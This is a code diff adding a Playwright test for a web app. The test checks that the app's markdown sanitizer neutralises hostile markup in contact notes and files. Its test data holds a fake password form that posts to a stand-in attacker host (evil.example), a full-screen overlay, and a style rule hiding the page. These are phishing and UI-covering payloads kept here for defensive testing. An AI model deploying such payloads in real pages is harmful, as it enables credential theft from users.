@@ -1,4 +1,4 @@
-import { readFileSync, rmSync } from "node:fs";
+import { mkdirSync, readFileSync, rmSync, writeFileSync } from "node:fs";
 import path from "node:path";
 import { fileURLToPath } from "node:url";
 import { expect, test, type Page } from "@playwright/test";
@@ -105,6 +105,81 @@ test.describe("markup from a file never runs in the inspector", () => {
     await expect(note).toHaveAttribute("id", `fn-${id}`);
     await expect(sheet.locator("[onmouseover]")).toHaveCount(0);
     await sheet.close();
+  });
+
+  /**
+   * Markdown shown as it reads (a chat's answer, a file, a contact's notes, a task, a log) goes through one
+   * sanitizer, web/src/safe-html.ts. No script runs by the sanitizer's defaults; what those leave is a message
+   * that lays itself over the app, or asks for a password in a form of its own.
+   */
+  test("markdown shown as it reads cannot cover the app or ask for a password", async ({ page, request }) => {
+    const notes = [
+      "A note with **bold** text and `code`.",
+      "",
+      `<div style="position:fixed;inset:0;z-index:9999;background:#fff">styled cover</div>`,
+      "",
+      `<div class="fixed inset-0 z-50 bg-white" id="root">classed cover</div>`,
+      "",
+      `<form action="https://evil.example/collect"><label>Password <input type="password" name="pw"></label><button formaction="https://evil.example/x">Sign in again</button></form>`,
+      "",
+      `<style>body { display: none !important }</style>`,
+      "",
+      `<textarea name="t">typed</textarea> <select><option>one</option></select> <input type="text" value="field">`,
+      "",
+      "- [ ] a step",
+      "- [x] a step done",
+      "",
+      "```js",
+      "const a = 1;",
+      "```",
+      "",
+    ].join("\n");
+    expect((await request.put("/api/settings", { data: { contacts: { enabled: true } } })).ok()).toBeTruthy();
+    const made = await request.post("/api/contacts", { data: { title: "Markup Probe", notes } });
+    expect(made.ok()).toBeTruthy();
+    const { slug } = (await made.json()) as { slug: string };
+    const name = "markup-probe-file.md";
+    const files = path.join(fixture(), "kraftwerk-data/files");
+    mkdirSync(files, { recursive: true });
+    writeFileSync(path.join(files, name), `# Probe file\n\n${notes}`);
+    try {
+      for (const open of [
+        async () => {
+          await page.goto(`/#/contacts/${slug}`);
+          return page.locator(".md-body").filter({ hasText: "styled cover" }).first();
+        },
+        async () => {
+          await page.goto(`/#/files/workspace?file=${name}`);
+          return page.locator(".files-md").first();
+        },
+      ]) {
+        const shown = await open();
+        await expect(shown).toBeVisible();
+        // The text is all there, as formatting: bold, code with its language, the task list's boxes.
+        await expect(shown).toContainText("styled cover");
+        await expect(shown).toContainText("classed cover");
+        await expect(shown).toContainText("Sign in again");
+        await expect(shown.locator("strong")).toHaveText("bold");
+        await expect(shown.locator("code.language-js")).toContainText("const a = 1;");
+        await expect(shown.locator("input[type='checkbox']")).toHaveCount(2);
+        await expect(shown.locator("input[type='checkbox'][checked]")).toHaveCount(1);
+        await expect(shown.locator("input:not([type='checkbox']), input:not([disabled])")).toHaveCount(0);
+        await expect(shown.locator("form, button, textarea, select, style, dialog")).toHaveCount(0);
+        await expect(shown.locator("[style], [id], [name], [formaction], [action]")).toHaveCount(0);
+        await expect(shown.locator("[class]:not([class^='language-'])")).toHaveCount(0);
+        // Nothing of it covers the app: the rail is still what is under the pointer where it stands.
+        expect(await page.evaluate(() => getComputedStyle(document.body).display)).not.toBe("none");
+        expect(await page.evaluate(() => document.querySelectorAll("#root").length)).toBe(1);
+        const covered = await shown.evaluate((el) => Array.from(el.querySelectorAll("*")).filter((n) => getComputedStyle(n).position === "fixed").length);
+        expect(covered).toBe(0);
+        await settled(page);
+        expect(await probe(page)).toBeUndefined();
+      }
+    } finally {
+      rmSync(path.join(files, name), { force: true });
+      await request.delete(`/api/contacts/${slug}`);
+      await request.put("/api/settings", { data: { contacts: { enabled: false } } });
+    }
   });
 
   test("a place's title is text on the map", async ({ page, request }) => {
